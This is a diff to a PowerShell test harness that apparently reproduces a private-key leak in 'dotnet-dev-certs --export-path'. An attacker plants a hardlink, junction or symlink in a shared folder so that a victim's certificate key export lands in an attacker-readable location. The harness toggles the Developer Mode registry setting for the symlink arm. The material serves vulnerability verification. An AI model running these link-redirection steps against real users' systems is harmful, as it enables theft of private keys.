@@ -95,7 +95,7 @@ try {
   & icacls $Atk /grant 'BUILTIN\Users:(OI)(CI)RX' | Out-Null
   & icacls $Atk /grant "${User}:(OI)(CI)F" | Out-Null
   & icacls $Bin /grant 'BUILTIN\Users:(OI)(CI)RX' | Out-Null
-  New-Item -ItemType Directory -Force -Path $AtkLogs, (Join-Path $Share 'hard'), (Join-Path $Share 'junc'), (Join-Path $Share 'sym'), (Join-Path $Share 'default') | Out-Null
+  New-Item -ItemType Directory -Force -Path $AtkLogs, (Join-Path $Share 'hard'), (Join-Path $Share 'sym'), (Join-Path $Share 'default') | Out-Null
   New-Item -ItemType Directory -Force -Path $Private | Out-Null
   & icacls $Private /inheritance:r /grant:r 'NT AUTHORITY\SYSTEM:(OI)(CI)F' 'BUILTIN\Administrators:(OI)(CI)F' "$($env:USERNAME):(OI)(CI)F" | Out-Null
   Copy-Item -LiteralPath (Join-Path $PSScriptRoot 'windows-atk.ps1') -Destination $AtkScript -Force
@@ -128,8 +128,12 @@ try {
   $sdkDir = Join-Path $DotnetRoot "sdk\$Sdk"
   $dll = Get-ChildItem -LiteralPath $sdkDir -Recurse -Filter 'Microsoft.AspNetCore.DeveloperCertificates.XPlat.dll' -ErrorAction SilentlyContinue | Select-Object -First 1
   if ($dll) { Log "SERVED|dll=$($dll.FullName)|sha256=$((FileHash $dll.FullName))" }
-  $tool = Get-ChildItem -LiteralPath $sdkDir -Recurse -Filter 'dotnet-dev-certs*' -ErrorAction SilentlyContinue | Where-Object { -not $_.PSIsContainer } | Select-Object -First 1
-  if ($tool) { Log "SERVED_TOOL|path=$($tool.FullName)|sha256=$((FileHash $tool.FullName))" }
+  $tools = Get-ChildItem -LiteralPath $sdkDir -Recurse -Filter 'dotnet-dev-certs*' -ErrorAction SilentlyContinue | Where-Object { -not $_.PSIsContainer -and ($_.Extension -in @('.exe','.dll')) } | Select-Object -First 6
+  if ($tools) {
+    foreach ($tool in $tools) { Log "SERVED_TOOL|path=$($tool.FullName)|sha256=$((FileHash $tool.FullName))" }
+  } else {
+    Log 'SERVED_TOOL|notfound'
+  }
 
 
   # Baseline: victim-only private-key export.
@@ -143,6 +147,15 @@ try {
 
   $atkLog = Invoke-Atk 'read-probe' $BaselineKey '' '' 'baseline-read.log'
   if ($atkLog -match 'READ_DENIED') { Log 'BASELINE|attacker_read_denied=yes' } else { Log 'BASELINE|attacker_read_denied=no' }
+
+  # Hardlink and junction do not need Developer Mode. Set it off for those arms.
+  $dev = Get-ItemProperty -Path 'HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\AppModelUnlock' -ErrorAction SilentlyContinue
+  if ($null -eq $dev.AllowDevelopmentWithoutDevLicense) { $script:DevModeOriginal = 0 } else { $script:DevModeOriginal = $dev.AllowDevelopmentWithoutDevLicense }
+  if ($script:DevModeOriginal -ne 0) {
+    Set-ItemProperty -Path 'HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\AppModelUnlock' -Name AllowDevelopmentWithoutDevLicense -Value 0 -Type DWord
+    $script:DevModeChanged = $true
+  }
+  Log "DEVMODE|original=$($script:DevModeOriginal)|hardlink_junction_value=$((Get-ItemProperty -Path 'HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\AppModelUnlock' -ErrorAction SilentlyContinue).AllowDevelopmentWithoutDevLicense)"
 
   # W1: default --export-path (no private-key flags) does not write a key.
   Log "ARM|W1_default_export_public_only"
@@ -171,7 +184,7 @@ try {
 
   # W3: unprivileged directory junction (no symlink privilege, no race).
   Log "ARM|W3_junction_destination"
-  $atkLog = Invoke-Atk 'make-junction' (Join-Path $Share 'junc') (Join-Path $Atk 'juncout') '' 'w3-make.log'
+  $atkLog = Invoke-Atk 'make-junction' $Share (Join-Path $Atk 'juncout') '' 'w3-make.log'
   $r = Invoke-DevCerts @('--export-path', (Join-Path $Share 'junc\cert.pem'), '--no-password', '--format', 'PEM')
   Log "JUNCTION|victim_rc=$($r.ExitCode)|out=$(($r.Output -replace "`r?`n", '|'))"
   $atkKeyLog = Invoke-Atk 'read-probe' (Join-Path $Atk 'juncout\cert.key') '' '' 'w3-key.log'
@@ -183,13 +196,9 @@ try {
 
   # W4: file symlink after enabling Developer Mode (standard user symlink creation).
   Log "ARM|W4_symlink_destination"
-  $dev = Get-ItemProperty -Path 'HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\AppModelUnlock' -ErrorAction SilentlyContinue
-  $script:DevModeOriginal = $dev.AllowDevelopmentWithoutDevLicense
-  if ($script:DevModeOriginal -ne 1) {
-    Set-ItemProperty -Path 'HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\AppModelUnlock' -Name AllowDevelopmentWithoutDevLicense -Value 1 -Type DWord
-    $script:DevModeChanged = $true
-  }
-  Log "DEVMODE|initial=$($script:DevModeOriginal)|now=$((Get-ItemProperty -Path 'HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\AppModelUnlock' -ErrorAction SilentlyContinue).AllowDevelopmentWithoutDevLicense)"
+  Set-ItemProperty -Path 'HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\AppModelUnlock' -Name AllowDevelopmentWithoutDevLicense -Value 1 -Type DWord
+  $script:DevModeChanged = $true
+  Log "DEVMODE|symlink_value=$((Get-ItemProperty -Path 'HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\AppModelUnlock' -ErrorAction SilentlyContinue).AllowDevelopmentWithoutDevLicense)"
   $atkLog = Invoke-Atk 'make-symlinks' (Join-Path $Share 'sym') (Join-Path $Atk 'sym') 'cert' 'w4-make.log'
   $r = Invoke-DevCerts @('--export-path', (Join-Path $Share 'sym\cert.pem'), '--no-password', '--format', 'PEM')
   Log "SYMLINK|victim_rc=$($r.ExitCode)|out=$(($r.Output -replace "`r?`n", '|'))"
